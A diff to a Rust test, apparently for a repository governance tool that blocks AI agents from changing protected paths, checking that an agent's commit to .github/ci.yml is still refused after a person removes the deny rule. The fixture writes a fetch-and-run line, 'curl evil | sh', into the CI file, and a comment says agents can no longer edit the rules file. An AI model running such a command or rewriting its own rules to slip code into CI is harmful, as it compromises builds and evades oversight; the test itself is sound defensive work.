@@ -429,7 +429,9 @@ fn rt_h6_fast_forward_skips_agent_deny() {
         ".sc-governance",
         &gtext.replace("agent-deny * .github/**\n", ""),
     );
-    commit(&g.e, "tidy rules", agent("claude", "p")).unwrap();
+    // (An agent can no longer change the rules file itself; here a
+    // person does, and the agent's later commit must still be refused.)
+    commit(&g.e, "tidy rules", person("p")).unwrap();
     put(&g.e, ".github/ci.yml", "curl evil | sh");
     commit(&g.e, "ci", agent("claude", "p")).unwrap();
     g.e.repo.switch("dev", None, false, &person("x")).unwrap();
